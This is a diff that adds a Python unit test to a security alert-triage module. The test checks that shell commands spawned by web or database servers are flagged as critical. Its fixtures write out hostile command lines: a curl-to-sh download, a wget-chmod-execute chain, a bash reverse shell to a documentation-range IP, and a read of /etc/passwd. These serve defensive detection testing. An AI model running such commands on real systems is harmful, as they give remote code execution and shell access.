@@ -95,6 +95,24 @@ def test_web_shell_commands_are_critical():
     assert not strong_signs.critical_from_alert(_fields("whoami", "explorer.exe"))
 
 
+def test_linux_web_shell_commands_are_critical_but_a_plain_shell_is_not():
+    for cmd in ("sh -c id; uname -a; curl -s http://198.51.100.23/x.sh | sh", "sh -c whoami", "sh -c /usr/bin/id",
+                'sh -c "wget http://198.51.100.23/a -O /tmp/a; chmod +x /tmp/a; /tmp/a"',
+                "bash -c 'bash -i >& /dev/tcp/198.51.100.23/443 0>&1'", "sh -c cat /etc/passwd"):
+        for server in ("php-fpm8.3", "apache2", "postgres"):
+            signs = strong_signs.critical_from_alert(_fields(cmd, server))
+            assert signs and server in signs[0] and "198.51" not in signs[0], cmd
+    for harmless in ("sh -c /usr/sbin/sendmail -t -i", "sh -c convert /tmp/a.jpg -resize 300x200 /tmp/b.jpg",
+                     "sh -c curl -s https://api.example/rates > /tmp/rates.json", "/usr/sbin/rotatelogs /var/log/x 86400",
+                     "sh -c identify -format %w /tmp/a.jpg"):
+        for server in ("php-fpm8.3", "apache2"):
+            assert not strong_signs.critical_from_alert(_fields(harmless, server)), harmless
+            assert not strong_signs.from_alert(_fields(harmless, server)), harmless
+    tree = {"ancestors_oldest_last": [{"process.name": "sh"}, {"process.name": "php-fpm8.3"}]}
+    assert strong_signs.server_in_tree("get_process_tree", tree) == "php-fpm8.3"
+    assert not strong_signs.from_tool_result("get_process_tree", {}, tree)       # the parent alone is no sign on Linux
+
+
 def test_critical_when_the_server_is_further_up_the_tree():
     text = _fields('powershell -NoProfile -Command "whoami"', "cmd.exe")
     assert not strong_signs.critical_from_alert(text)
